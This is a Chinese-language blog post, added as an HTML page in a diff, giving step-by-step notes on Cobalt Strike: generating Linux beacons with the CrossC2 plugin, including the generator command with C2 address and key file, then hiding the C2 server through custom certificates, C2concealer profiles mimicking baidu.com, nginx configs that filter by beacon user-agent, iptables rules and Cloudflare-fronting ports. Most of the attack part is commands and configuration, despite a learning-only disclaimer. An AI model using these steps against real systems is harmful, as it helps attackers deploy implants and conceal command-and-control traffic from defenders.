@@ -1,0 +1,728 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>CS 使用与隐藏 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="工具使用,Cobalt Strike,Cobalt Strike,Linux," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>CS 使用与隐藏</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2023-03-07
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%B7%A5%E5%85%B7%E4%BD%BF%E7%94%A8/">
+            工具使用
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="CS 使用与隐藏"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <h3 id="CS-CrossC2-linux主机上线插件"><a href="#CS-CrossC2-linux主机上线插件" class="headerlink" title="CS CrossC2 linux主机上线插件"></a>CS CrossC2 linux主机上线插件</h3><p>CrossC2 插件下载地址：<a target="_blank" rel="noopener" href="https://github.com/gloxec/CrossC2">https://github.com/gloxec/CrossC2</a><br>使用简介：<a target="_blank" rel="noopener" href="https://gloxec.github.io/CrossC2/zh_cn/">https://gloxec.github.io/CrossC2/zh_cn/</a><br>CrossC2 是一款CobaltStrike 跨平台beacon 的插件，支持windows，linux，macOS，IOS，Android平台</p>
+<h5 id="本地测试环境：cs4-5"><a href="#本地测试环境：cs4-5" class="headerlink" title="本地测试环境：cs4.5"></a>本地测试环境：cs4.5</h5><h6 id="注意事项"><a href="#注意事项" class="headerlink" title="注意事项"></a>注意事项</h6><p>CrossC2 插件只支持HTTPS beacon 的监听上线</p>
+<h6 id="使用方法"><a href="#使用方法" class="headerlink" title="使用方法"></a>使用方法</h6><p>下载插件CrossC2.cna</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">下载插件CrossC2.cna</span><br></pre></td></tr></table></figure>
+
+<p><strong>genCrossC2</strong><br>genCrossC2 是用来生成beacon文件的，可根据当前cs客户端 系统架构来选择下载对应的版本。</p>
+<p><img src="/images/notes/007/image-20230307133616000.png" alt="image-20230307133616000"></p>
+<p>我这里使用windwos系统启动cs客户端，下载genCrossC2解压之后得到三个文件</p>
+<p><img src="/images/notes/007/image-20230307133616001.png" alt="image-20230307133616001"></p>
+<p>创建cs监听器之后</p>
+<p><img src="/images/notes/007/image-20230307133616002.png" alt="image-20230307133616002"></p>
+<p>把cs服务端目录下的 <code>.cobaltstrike.beacon_keys 密钥文件复制到CrossC2目录下，该文件是隐藏文件，需要ls -la查看</code><br><code>CrossC2 插件目录</code>修改 CrossC2.cna<code>脚本中</code>genCC2<code>路径为真实路径创建监听器选择已有的https beacon 监听器生成之后监听器多了一个CrossC2的监听器且在cs 客户端目录下生成beacon 文件复制到linux上加可执行权限执行上线也可以使用genCrossC2 生成beacon文件</code></p>
+<p><img src="/images/notes/007/image-20230307133616003.png" alt="image-20230307133616003"></p>
+<p><img src="/images/notes/007/image-20230307133616004.png" alt="image-20230307133616004"></p>
+<p><img src="/images/notes/007/image-20230307133616005.png" alt="image-20230307133616005"></p>
+<p><img src="/images/notes/007/image-20230307133616006.png" alt="image-20230307133616006"></p>
+<p><img src="/images/notes/007/image-20230307133616007.png" alt="image-20230307133616007"></p>
+<p><img src="/images/notes/007/image-20230307133616008.png" alt="image-20230307133616008"></p>
+<p><img src="/images/notes/007/image-20230307133616009.png" alt="image-20230307133616009"></p>
+<p><img src="/images/notes/007/image-20230307133616010.jpg" alt="image-20230307133616010"></p>
+<p><img src="/images/notes/007/image-20230307133616011.png" alt="image-20230307133616011"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">genCrossC2.Win.exe 192.168.216.200 443 .cobaltstrike.beacon_keys null Linux x64 testa</span><br><span class="line">genCrossC2.Win.exe cs上线ip地址 端口 密钥文件 null 系统 x64 生成文件名</span><br></pre></td></tr></table></figure>
+
+<p><code>同样可以上线正常执行命令</code></p>
+<p><img src="/images/notes/007/image-20230307133616012.png" alt="image-20230307133616012"></p>
+<p><img src="/images/notes/007/image-20230307133616013.png" alt="image-20230307133616013"></p>
+<p><img src="/images/notes/007/image-20230307133616014.png" alt="image-20230307133616014"></p>
+<h3 id="CS-隐藏"><a href="#CS-隐藏" class="headerlink" title="CS 隐藏"></a>CS 隐藏</h3><h6 id="修改cs的默认证书"><a href="#修改cs的默认证书" class="headerlink" title="修改cs的默认证书"></a>修改cs的默认证书</h6><p>这里有两种方式：<br>第一种：自定义生成证书</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">#生成</span><br><span class="line">keytool -keystore cobaltstrike.store -storepass 123456 -keypass 123456 -genkey -keyalg RSA -alias baidu.com -dname &quot;CN=(cc), OU=(dd), O=(ee), L=(ff), ST=(gg), C=(hh)&quot;</span><br><span class="line"></span><br><span class="line">#转成行业标准证书</span><br><span class="line">keytool -importkeystore -srckeystore cobaltstrike.store -destkeystore cobaltstrike.store -deststoretype pkcs12</span><br></pre></td></tr></table></figure>
+
+<p>第二种：如果使用域前置方式上线，在dns中申请https证书下载pem证书与key</p>
+<p><img src="/images/notes/007/image-20211001232155000.png" alt="image-20211001232155000"></p>
+<p>把证书与私钥key分别复制保存为test.com.pem, test.com.key.pem到本地</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">#根据证书和私钥生成test.com.p12 证书</span><br><span class="line">openssl pkcs12 -export -in test.com.pem -inkey test.com.key.pem -out test.com.p12 -name test.com -passout pass:123456 </span><br><span class="line"></span><br><span class="line"># 根据test.com.p12 证书 转为store 文件</span><br><span class="line"> keytool -importkeystore -deststorepass 123456 -destkeypass 123456 -destkeystore test.com.store -srckeystore test.com.p12 -srcstoretype PKCS12 </span><br><span class="line">     -srcstorepass 123456 -alias test.com</span><br></pre></td></tr></table></figure>
+
+<p>查看证书详细信息</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">keytool -list -v -keystore cobaltstrike.store</span><br></pre></td></tr></table></figure>
+
+<h6 id="修改cs端口，证书密码，修改teamserver-文件"><a href="#修改cs端口，证书密码，修改teamserver-文件" class="headerlink" title="修改cs端口，证书密码，修改teamserver 文件"></a>修改cs端口，证书密码，修改teamserver 文件</h6><p>修改为自己设置的端口，证书名，证书密码</p>
+<p><img src="/images/notes/007/image-20211001232155001.png" alt="image-20211001232155001"></p>
+<h6 id="C2profile配置文件"><a href="#C2profile配置文件" class="headerlink" title="C2profile配置文件"></a>C2profile配置文件</h6><p>c2profile 文件的作用是定义Beacon发送数据包的header头，还有一些返回数据内容，证书等等<br>第三方工具生成c2profile</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">https://github.com/FortyNorthSecurity/C2concealer</span><br><span class="line">安装</span><br><span class="line">chmod u+x install.sh</span><br><span class="line">./install.sh</span><br></pre></td></tr></table></figure>
+
+<p>使用：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">C2concealer --variant 1 --hostname www.baidu.com</span><br><span class="line">选择3模式，之后输入修改后的cobaltstrike.store 证书和密码</span><br></pre></td></tr></table></figure>
+
+<p>之后会在当前目录下生成随机命名的.profile文件.profile文件 介绍打开生成的.profile文件如下，可以设置这个beacon 数据包中useragent头的值，dns上线的beacon 值。（注意如果使用nginx 反向配置cs，需要把profile配置中server的 header “Content-Type” “application&#x2F;*; charset&#x3D;utf-8”;），不然会出现上线执行命令不回显等情况。发送http数据包时的客户端 header头内容，请求url等等，server端内容配置等等</p>
+<p><img src="/images/notes/007/image-20211001232155002.png" alt="image-20211001232155002"></p>
+<p><img src="/images/notes/007/image-20211001232155003.png" alt="image-20211001232155003"></p>
+<p>nginx反向设置Linux安装nginx 可以自行百度安装，选择源码安装或者系统安装安装之后找到nginx配置文件，在nginx&#x2F;conf&#x2F;nginx.conf进行配置http 监听器设置</p>
+<p><img src="/images/notes/007/image-20211001232155004.png" alt="image-20211001232155004"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br></pre></td><td class="code"><pre><span class="line">如下使用nginx进行反向转发，</span><br><span class="line">1、当只使用nginx进行转发隐藏cs不使用域前置时，server_name 的值可以为lcoalhost</span><br><span class="line">2、使用nginx+域前置时，server_name 为域名。</span><br><span class="line"></span><br><span class="line">listen是要nginx监听的端口</span><br><span class="line">localtion 里面可以使用if来判断头部的标识来确实是否是cs beacon的上线请求，放过数据包或者不给访问</span><br><span class="line">proxy_pass 是转发给cs的上线端口</span><br><span class="line"></span><br><span class="line">server &#123;</span><br><span class="line">        listen       80;</span><br><span class="line">        server_name  test.com;</span><br><span class="line">	   proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;</span><br><span class="line"></span><br><span class="line">                location ~*/ &#123;</span><br><span class="line">                        if ($http_user_agent != &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:85.0)&quot;) &#123;  </span><br><span class="line">                        return 403;</span><br><span class="line">                &#125;               </span><br><span class="line">                proxy_pass  http://127.0.0.1:800;</span><br><span class="line">                &#125;</span><br><span class="line"></span><br><span class="line">       </span><br><span class="line">        error_page   500 502 503 504  /50x.html;</span><br><span class="line">        location = /50x.html &#123;</span><br><span class="line">            root   html;</span><br><span class="line">        &#125;</span><br><span class="line"></span><br><span class="line">        </span><br><span class="line">       </span><br><span class="line">    &#125;</span><br></pre></td></tr></table></figure>
+
+<p>https 监听器设置</p>
+<p><img src="/images/notes/007/image-20211001232155005.png" alt="image-20211001232155005"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line">server &#123;</span><br><span class="line">        	listen       443 ssl;</span><br><span class="line">       	server_name  test.com;</span><br><span class="line">	  	ssl_certificate &quot;/root/cs4.5/test.com.pem&quot;;</span><br><span class="line">	   	ssl_certificate_key &quot;/root/cs4.5/test.com.key.pem&quot;;</span><br><span class="line">		ssl_session_cache shared:SSL:1m;</span><br><span class="line">		ssl_session_timeout  1440m;</span><br><span class="line">		ssl_protocols TLSv1 TLSv1.1 TLSv1.2; # managed by Certbot</span><br><span class="line">		ssl_prefer_server_ciphers on; # managed by Certbot</span><br><span class="line">		proxy_set_header X-Forwarded-For $proxy_add_x_forwarded_for;</span><br><span class="line"></span><br><span class="line">                location ~*/ &#123;</span><br><span class="line">                        if ($http_user_agent != &quot;Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:85.0)&quot;) &#123;  </span><br><span class="line">                        return 403;</span><br><span class="line">                &#125;               </span><br><span class="line">                proxy_pass  https://127.0.0.1:4433;</span><br><span class="line">                &#125;</span><br><span class="line"></span><br><span class="line">       </span><br><span class="line">        error_page   500 502 503 504  /50x.html;</span><br><span class="line">        location = /50x.html &#123;</span><br><span class="line">            root   html;</span><br><span class="line">        &#125;</span><br><span class="line">      &#125;</span><br></pre></td></tr></table></figure>
+
+<p>启动nginxcs 创建监听器 http，https同理防火墙设置</p>
+<p><img src="/images/notes/007/image-20211001232155006.png" alt="image-20211001232155006"></p>
+<p><img src="/images/notes/007/image-20211001232155007.png" alt="image-20211001232155007"></p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">iptables -A INPUT -s 127.0.0.1 -p tcp --dport 43211 -j ACCEPT</span><br><span class="line">iptables -A INPUT -p tcp --dport 43211 -j DROP</span><br></pre></td></tr></table></figure>
+
+<p>注意 http port 端口只能设置成以下几个：<br><code>80,8080,8880,2052,2082,2086,2095</code><br>如果是 https 的监听端口只能设置成以下几个：<br><code>443,2053,2083,2087,2096,8443;</code><br>因为这是 Cloudflare 仅支持的端口，所以没办法把监听器设置成其他端口。</p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2023/03/07/CS%20%E4%BD%BF%E7%94%A8%E4%B8%8E%E9%9A%90%E8%97%8F/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/Cobalt-Strike/">
+              #Cobalt Strike
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/Linux/">
+              #Linux
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2023/01/04/linux%20%E6%8F%90%E6%9D%83%E5%90%88%E9%9B%86/" target="_self">linux 提权合集</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2023/03/09/%E5%9F%9F%E4%B8%BB%E6%9C%BA%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86%E9%9C%80%E8%A6%81%E6%94%B6%E9%9B%86%E5%93%AA%E4%BA%9B%E4%BF%A1%E6%81%AF/" target="_self">域主机信息收集需要收集哪些信息</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
+      document.documentElement.scrollTop = 0;
+      document.body.scrollTop = 0;
+      clearInterval(timer);
+    } else {
+      document.documentElement.scrollTop = scrollTop - step;
+      document.body.scrollTop = scrollTop - step;
+    }
+  }, delay);
+}
+
+document.addEventListener("scroll", handleScoll(), false);
+
+document.querySelector(".back-to-top").addEventListener("click", backToTop, false);
+
+</script>
+
+    </div>
+
+    
+      <script type="text/javascript" src="//cdnjs.cloudflare.com/ajax/libs/mathjax/2.7.5/MathJax.js?config=TeX-MML-AM_CHTML" async></script>
+<script>
+  (() => {
+    const mathjaxConfig = {
+      showProcessingMessages: false, //关闭js加载过程信息
+      messageStyle: "none", //不显示信息
+      jax: ["input/TeX", "output/HTML-CSS"],
+      tex2jax: {
+        inlineMath: [["$", "$"], ["\\(", "\\)"]], //行内公式选择符
+        displayMath: [["$$", "$$"], ["\\[", "\\]"]], //段内公式选择符
+        skipTags: ["script", "noscript", "style", "textarea", "pre", "code", "a"] //避开某些标签
+      },
+      "HTML-CSS": {
+        availableFonts: ["STIX", "TeX"], //可选字体
+        showMathMenu: false //关闭右击菜单显示
+      }
+    }
+
+    let mathjaxInterval = setInterval(() => {
+      if(!window.MathJax){
+        return;
+      }
+      window.MathJax.Hub.Config(mathjaxConfig)
+      window.MathJax.Hub.Queue(["Typeset", MathJax.Hub, document.getElementById('app')])
+
+      clearInterval(mathjaxInterval)
+    }, 10)    
+  })()
+</script>
+    
+
+    <script src="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.js" async></script>
+<script async>
+  let fancyTimer = setInterval(function(){
+    if(!window.$){
+      return;
+    }
+    $(document).ready(function() {
+      $(".post img").each(function () {
+        if($(this).parent().get(0).tagName.toLowerCase() === "a") {
+          return;
+        }
+        // $(this).attr("data-fancybox", "gallery"); // if you add 'data-fancybox', img will display after showed
+        var element = document.createElement("a");
+        $(element).attr("data-fancybox", "gallery");
+        $(element).attr("href", $(this).attr("src"));
+        $(this).wrap(element);
+      });
+      
+      clearInterval(fancyTimer);
+    });
+  }, 10);
+</script>
+
+    
+  </body>
+
+</html>
